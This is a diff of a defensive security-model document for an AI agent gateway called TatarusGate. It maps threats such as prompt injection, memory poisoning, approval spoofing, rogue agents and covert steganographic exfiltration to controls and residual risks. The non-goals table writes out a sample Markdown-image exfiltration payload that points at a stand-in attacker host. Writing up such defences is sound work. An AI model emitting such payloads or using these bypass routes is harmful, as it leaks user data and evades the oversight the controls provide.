+| **Stolen delegation token replay** | Sender key binding (`cnf`); only designated audience may exchange | **Enforced** | [Delegation](architecture.md#identity-and-delegation) |
+| **PEP replays agent proof** | High-assurance proof binds target, canonical body, token, timestamp, and single-use nonce | **Enforced** | [Delegation](architecture.md#identity-and-delegation) |
+| **Hop bypass via protocol switch** | Hop spent by callee nature (agent or `agentic: true`), not transport (MCP/A2A/HTTP) | **Enforced** | [Delegation](architecture.md#identity-and-delegation) |
+| **Parser differential** | PEP forwards exact JCS-canonicalized bytes evaluated by Engine | **Enforced** | [Mediation](architecture.md#tool-mcp-and-a2a-mediation) |
+| **Rug-pull tool definition drift** | Per-field `rfc8785-jcs-v2` pin; gateway serves pinned text, denies drift | **Enforced** | [Mediation](architecture.md#tool-mcp-and-a2a-mediation) |
+| **Action-class spoofing** | Policy reads Registry-signed action class, ignores MCP server hints | **Enforced** | [Policy Guide](policy-guide.md) |
+| **Approval display spoofing** | Signs canonical request digest `H`; code-entry binds to Token Service independent notice | **Enforced** | [Human Approval](architecture.md#human-approval) |
+| **TOCTOU state change before dispatch** | Preview bound in signed digest and verified at dispatch (`expected-preview-digest`); gap disclosed on UI if backend unsupported | **Enforced** / **Bounded** | [Human Approval](architecture.md#human-approval) |
+| **Approval fatigue flood** | Rate limits, lanes, duplicate merging, rotas, pressure alert, monthly phishing drills | **Bounded** + **Detected** | [Human Approval](architecture.md#human-approval) |
+| **Split-transfer smurfing** | Cumulative limits per user/agent/window reserved in Token Service PostgreSQL tx | **Enforced** | [Policy Guide](policy-guide.md) |
+| **Taint laundering (memory / new session)** | Taint follows memory partitions and workload `stateIsolation`; child roots linked to serving trees | **Bounded** | [Data Protection](spec/architecture.md#data-protection) |
+| **Trusted-value impersonation** | Short/low-entropy values and schema literals never inherit trust | **Enforced** | [Inspection](architecture.md#inspection-pipeline) |
+| **Injection via user paste** | Input-method metadata, per-route Zone 3 demotion, approver flag. *Residual:* pasted text stays Zone 2 unless route demotes it. | **Bounded** | [Inspection](architecture.md#inspection-pipeline) |
+| **Spotlighting marker forgery** | Unpredictable per-tree seed; marker-shaped strings stripped from content | **Bounded** | [Inspection](architecture.md#inspection-pipeline) |
+| **Reversible-token exfiltration** | Detokenization allowed only toward destinations cleared for that data class and user | **Enforced** | [Data Protection](spec/architecture.md#data-protection) |
+| **A2A webhook exfiltration** | Push notifications disabled by default; treated as `external_sink` when enabled | **Enforced** | [Mediation](architecture.md#tool-mcp-and-a2a-mediation) |
+| **Unregistered hosted-tool bypass** | Unregistered provider tools stripped from requests; responses treated as Zone 3 | **Enforced** | [Mediation](architecture.md#tool-mcp-and-a2a-mediation) |
+| **Shell obfuscation** | Command rules are advisory; sandbox (egress-deny, zero ambient creds) is the boundary | **Bounded** | [Sandboxed Execution](spec/architecture.md#sandboxed-execution) |
+| **Cross-user pooling in legacy servers** | Single-call-at-a-time proxy shim; connection pool flushed between calls | **Bounded** | [Sandboxed Execution](spec/architecture.md#sandboxed-execution) |
+| **Revocation DoS** | Dual delivery (push + pull), reserved capacity, degradation ladder | **Bounded** | [Degradation Ladder](deployment.md#revocation-freshness-and-the-degradation-ladder) |
+| **Clock manipulation** | Authenticated time (RFC 8915) checked against signed heartbeat; > 500 ms skew marks node stale | **Enforced** | [Degradation Ladder](deployment.md#revocation-freshness-and-the-degradation-ladder) |
+| **State-store tampering (clear taint)** | Authoritative watermark in Token Service; signed node records can only tighten state | **Enforced** | [Key Management](architecture.md#key-management) |
+| **Look-alike repo supply-chain build** | Provenance pins source repo + builder + independent rebuild digest match | **Enforced** | [Build Integrity](spec/architecture.md#build-and-release-integrity) |
+| **Policy probing / oracle** | Callers receive generic denial reason; details stay in receipt; burst raises alert | **Bounded** + **Detected** | [Request Lifecycle](architecture.md#the-eight-gate-request-lifecycle) |
+| **Protocol downgrade** | Explicit per-route revision/transport allowlist; zero silent fallback; attempts logged | **Enforced** | [Architecture](architecture.md) |
 
 ---
 
 ## OWASP Top 10 for Agentic Applications (2026)
 
-| Risk | Main Controls | Residual Risk |
-|------|--------------|---------------|
-| **ASI01 — Agent goal hijack** | Policy outside the model, data zones, spotlighting, fast and deep inspection paths, taint rules. | A hijacked agent can still use what it is allowed without approval, including in-scope additive writes. Pasted text counts as the user's words unless a route demotes it. |
-| **ASI02 — Tool misuse and exploitation** | Policy and argument rules, argument provenance, record-level ownership checks, action classes, approval, budgets, and credentials bound to one operation. | Harm inside the allowed arguments. A call whose outcome is unknown until it is resolved. |
-| **ASI03 — Identity and privilege abuse** | SVIDs bound to image and instance, key-bound tokens, narrowing at every hop, high-assurance proof, the vault. | A compromised workload acts as itself until revoked. A compromised enforcement point holds its trees for up to 15 minutes (default mode). A credential a cloud provider has already issued stays valid there until it expires. |
-| **ASI04 — Agentic supply chain vulnerabilities** | AgentBOM admission with pinned sources, tool/instruction/prompt pins, skill scanning, image signatures, sandboxing. | A harmful tool that a human approved. A server that changes behaviour without changing its definition. A hosted server whose build cannot be attested. |
-| **ASI05 — Unexpected code execution** | Sandboxed MCP servers, the code-execution action class, egress enforcement, no interpreter inside an enforcement point. | A sandbox escape. A local shell under a coding agent that always fails open. A high-impact tool with no operation template, where the binding stops at the server. |
-| **ASI06 — Memory and context poisoning** | The memory guard, owner and trust partitions, provenance, expiry, taint that follows memory, skills verified at load. | Stores TatarusGate does not mediate. Memory held inside the agent process outside middleware mode. |
-| **ASI07 — Insecure inter-agent communication** | Mutual TLS, signed Agent Cards, per-operation authorization, hop semantics by callee kind, message signatures on partner routes. | A partner compromised inside its own estate. |
-| **ASI08 — Cascading failures** | Hop budget, cost budgets, a call budget per tree (200 default), bulkheads, the degradation ladder, admission control. | An outage when a shared fail-closed dependency is lost beyond its tolerance. |
-| **ASI09 — Human-agent trust exploitation** | Approval of raw arguments on a dedicated origin, an independent notice, code-entry mode, rate limits, drills. | A human who approves a harmful request that was shown accurately. A lying signing page for approvals in compare mode. |
-| **ASI10 — Rogue agents** | A named owner and an expiry for every agent, behaviour detection, the kill switch, discovery scans. | Agents that never touch an enforcement point, until discovery. Work that a backend accepted before the kill. |
+| Risk | Primary controls | Accepted residual risk |
+|------|-----------------|------------------------|
+| **ASI01 — Agent goal hijack** | External Cedar policy, data zones, spotlighting, fast/deep inspection, taint rules | Actions already allowed without approval (including in-scope additive writes); un-demoted user pastes |
+| **ASI02 — Tool misuse & exploitation** | Argument schemas & provenance, record ownership, Registry action classes, approvals, budgets, operation-bound creds | Abuse within permitted arguments; unrecorded outcomes until reconciled |
+| **ASI03 — Identity & privilege abuse** | Digest-bound SVIDs, key-bound 60 s tokens, hop narrowing, high-assurance proof, Token Vault | Compromised workload acts as itself until revoked; compromised PEP holds trees ≤ 15 min (default); already-issued cloud creds live until expiry |
+| **ASI04 — Agentic supply-chain vulnerabilities** | Source-pinned AgentBOM admission, tool/instruction/prompt pins, skill scanning, image signatures, sandboxing | Malicious tool approved by reviewers; server changing behavior behind unchanged schema; unattestable hosted SaaS builds |
+| **ASI05 — Unexpected code execution** | Sandboxed MCP servers, `code_execution` class, egress deny, no interpreter in PEP | Kernel/sandbox escape; local coding-agent shell failing open; high-impact tool lacking operation template |
+| **ASI06 — Memory & context poisoning** | Memory guard, owner/trust partitions, provenance, expiry, sticky taint, verified skills | Unmediated memory stores; in-process agent memory outside middleware |
+| **ASI07 — Insecure inter-agent communication** | mTLS, signed Agent Cards, per-operation authz, callee-based hop budget, RFC 9421 partner signatures | Partner compromised inside its own trust domain |
+| **ASI08 — Cascading failures** | Hop/cost/call budgets (200 calls/tree), bulkheads, degradation ladder, admission control | Outage if shared fail-closed dependency exceeds outage tolerance |
+| **ASI09 — Human-agent trust exploitation** | Dedicated Verifier origin, raw argument display, independent notice, code-entry mode, rate limits, monthly drills | Human approving an accurately displayed harmful request; lying Verifier in compare mode |
+| **ASI10 — Rogue agents** | Named owner & grant expiry, behavior detection, kill switch, ShadowScan discovery | Agents bypassing PEPs until discovery; backend work already accepted before kill |
 
-The specification's control matrix is not yet published in this repository. [Compliance](compliance.md) names the evidence an auditor can ask for under each risk and maps to NIST SP 800-53.
-
----
-
-## The Supply Chain of Agency
-
-An agent's behaviour is shaped by three supply chains. Any of them can be compromised independently.
-
-| Layer | Attack surface | Target controls |
-|-------|---------------|-----------------|
-| **Data** — training, fine-tuning, RAG corpora, memory files | A poisoned document can steer an agent. | [Data zones](spec/architecture.md#data-zones) classify inputs by origin. Zone 3 content taints the delegation tree. The memory guard checks provenance, scope and expiry on mediated reads and writes. |
-| **Models** — weights, serialization, metadata | Loading an untrusted model can compromise its host. | The [AgentBOM](spec/architecture.md#what-an-agentbom-configures) identifies models in the approved inventory. A digest identifies the artifact. Its loader still needs to handle untrusted input safely. |
-| **Tools & registries** — MCP servers, A2A agents, plugins, package registries | An update can change a tool after approval. | The gateway pins tool definitions and server instructions and checks for drift. A server can still change its behaviour behind an unchanged definition. |
-
-The [gateway incidents](#real-world-context) illustrate two different risks. A compromised build dependency can expose publishing credentials. A published artifact can also differ from the reviewed source. The [build and release controls](spec/architecture.md#build-and-release-integrity) address both risks.
-
-The same reasoning applies to agents in the development environment. Keep issue triage separate from release authority. Include editor extensions and transport libraries in dependency review.
-
-> A signed [AgentBOM](https://github.com/aisecnomad/Nexus-Symbiote) helps operators identify affected agents when a component changes. This is a project design choice. See the [compliance mappings](compliance.md#framework-mappings) for the evidence relevant to each framework.
+*Note:* The specification's full control matrix is not yet published in this repository. See [Compliance](compliance.md) for auditor evidence checklists and NIST SP 800-53 mappings.
 
 ---
 
-## What TatarusGate Does Not Solve
+## The supply chain of agency
 
-| Gap | Why |
-|-----|-----|
-| **Manipulation of the model itself** | TatarusGate controls the boundary around the model. It cannot change the model's weights, training, or internal reasoning. Prompt injection defence is probabilistic — the deterministic controls (policy, approval, delegation) catch what inspection misses. |
-| **Covert channels inside output that policy allows** | If policy permits an agent to write to a destination, the content of that write is bounded by inspection but not eliminated as a channel. Steganographic exfiltration in allowed output is not detected. |
-| **Traffic that never reaches an enforcement point** | An agent that bypasses the gateway — through a misconfigured network policy, a local tool that doesn't go through middleware, or a SaaS grant that the discovery scanner hasn't found — is outside TatarusGate's control until discovered. Network policy and discovery scans reduce the gap; they do not close it. |
+An agent's behavior is governed by three independent supply chains:
+
+| Supply chain | Attack surface | Target controls |
+|--------------|---------------|-----------------|
+| **Data** (training, RAG corpora, memory) | Poisoned documents steer model behavior | Origin-based [Data Zones](spec/architecture.md#data-zones), Zone 3 tree taint, and provenance/expiry checks on mediated memory |
+| **Models** (weights, serialization, metadata) | Untrusted weights or unsafe loaders compromise host | [AgentBOM](spec/architecture.md#what-an-agentbom-configures) pins model digests in approved inventory; safe weight loading remains an **Assumed** runtime invariant |
+| **Tools & registries** (MCP servers, A2A agents, plugins) | Post-approval updates mutate tool behavior | Digest pins on definitions and instructions detect drift; behavioral drift behind unchanged schemas remains residual risk |
+
+Apply the same boundary to development-environment agents: isolate issue triage from release authority, and include IDE extensions and transport libraries in dependency review. A signed [AgentBOM](https://github.com/aisecnomad/Nexus-Symbiote) maps which agents are affected when an upstream component changes (see [Compliance](compliance.md#framework-mappings)).
 
 ---
 
-*This document covers the security model as designed. For deployment-specific controls, see [Deployment Guide](deployment.md). For compliance mappings and evidence, see [Compliance](compliance.md).*
+## Non-goals: what TatarusGate does not solve
+
+| Out-of-scope threat | Why it remains outside the boundary |
+|---------------------|-------------------------------------|
+| **Manipulating the model's internal reasoning & hidden CoT** | TatarusGate guards the boundary around the model, not its weights, training, or hidden chain-of-thought. Hosted providers may also silently update weights; pin model versions and run continuous behavioral canaries. |
+| **Covert channels inside allowed outputs** | If policy permits writing to an external destination (tickets, commits, allowed SaaS), steganographic exfiltration inside allowed payloads cannot be eliminated — egress DLP and payload/entropy budgets raise attacker cost only. |
+| **Client-side Markdown image exfiltration** | Payloads like `![exfil](https://attacker.example/leak?d=...)` trigger requests from the **user's browser**, outside the gateway's egress proxy. Close this at the UI rendering layer with strict CSP, Markdown sanitization, and an isolating image proxy. |
+| **Traffic that bypasses the enforcement point** | Misconfigured CNI policies, unmediated local shells, or undiscovered SaaS grants bypass the PEP until found by network enforcement (**Assumed**) or discovery scans (**Detected**). |
+| **Compromised policy signing / CI pipeline** | If both required policy signers or the build pipeline are compromised, malicious policies or tool binaries can be signed. Mitigate with hardware signer roots, multi-party review, independent rebuilds, and immutable off-node audit logs. |
+
+---
+
+*Related: [Architecture](architecture.md) · [Deployment & Runbooks](deployment.md) · [Policy Guide](policy-guide.md) · [Compliance](compliance.md) · [Security Policy](../SECURITY.md)*
